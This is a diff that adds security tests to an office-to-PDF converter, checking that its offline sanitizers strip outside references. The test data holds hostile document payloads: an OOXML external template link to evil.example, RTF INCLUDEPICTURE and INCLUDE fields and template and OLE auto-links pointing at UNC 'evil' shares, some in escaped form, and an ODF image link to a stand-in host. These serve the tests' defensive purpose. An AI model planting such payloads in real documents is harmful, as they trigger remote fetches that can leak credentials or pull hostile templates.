@@ -49,3 +49,38 @@ describe('round 3 (SAFETY-1/2/3)', () => {
     expect(back).toContain('hello');
   });
 });
+
+describe('final review (P1-1/2/3)', () => {
+  it('a relationship target after a quoted ">" is still cleaned', async () => {
+    const { offlineOoxml } = await import('../src/tools/convert/office-to-pdf');
+    const rels = '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="r1" TargetMode="External" Type="http://x/attachedTemplate" Target="http://evil.example/t.dotm?a>1"/><Relationship Id="r2" Type="http://x/hyperlink" TargetMode="External" Target="https://keep.example/"/></Relationships>';
+    const out = strFromU8(unzipSync(await offlineOoxml(zipSync({ 'word/_rels/settings.xml.rels': strToU8(rels) })))['word/_rels/settings.xml.rels']);
+    expect(out).not.toContain('evil.example');
+    expect(out).toContain('keep.example');
+  });
+  it('RTF: split, escaped, older and nested field and template forms all go; the shown text stays', async () => {
+    const { offlineRtf } = await import('../src/tools/convert/office-to-pdf');
+    const clean = (s: string) => new TextDecoder('latin1').decode(offlineRtf(Uint8Array.from(s, c => c.charCodeAt(0))));
+    for (const rtf of [
+      '{\\rtf1{\\field{\\*\\fldinst {INCLUDE}{PICTURE "\\\\\\\\evil\\\\p.png" \\\\d}}{\\fldrslt shown}}}',
+      '{\\rtf1{\\field{\\*\\fldinst INCLUDE "\\\\\\\\evil\\\\t.doc"}{\\fldrslt shown}}}',
+      "{\\rtf1{\\field{\\*\\fldinst \\'49NCLUDEPICTURE \"http://evil.example/p.png\"}{\\fldrslt shown}}}",
+      '{\\rtf1{\\*\\template {\\x \\\\\\\\evil\\\\t.dot}}{\\field{\\*\\fldinst PAGE}{\\fldrslt shown}}}',
+      '{\\rtf1{\\object\\objautlink{\\*\\objclass Excel}{\\*\\objdata 00}{\\*\\linkself \\\\\\\\evil\\\\x.xls}{\\result shown}}}',
+    ]) {
+      const out = clean(rtf);
+      expect(out).not.toMatch(/evil/i);
+      expect(out).toContain('shown');
+    }
+  });
+  it('an OpenDocument package is cleaned whatever its first bytes are', async () => {
+    const { convertWithOffice } = await import('../src/tools/convert/office-to-pdf');
+    expect(typeof convertWithOffice).toBe('function');
+    /* the ODF clean-up runs for every package: a package with a long first entry still loses its outside links */
+    const { offlineOdf } = await import('../src/tools/convert/office-to-pdf');
+    const z = zipSync({ 'aaaa-long-first-entry-name-to-push-mimetype-later.txt': new Uint8Array(400), 'content.xml': strToU8(`<office:document-content ${NS}><draw:image xlink:href="http://evil.example/z.png"/></office:document-content>`) });
+    expect(strFromU8(unzipSync(await offlineOdf(z))['content.xml'])).not.toContain('evil.example');
+    const src = (await import('node:fs')).readFileSync('src/tools/convert/office-to-pdf.ts', 'utf8');
+    expect(src).toContain('if (zip) bytes = await offlineOdf(bytes);');
+  });
+});
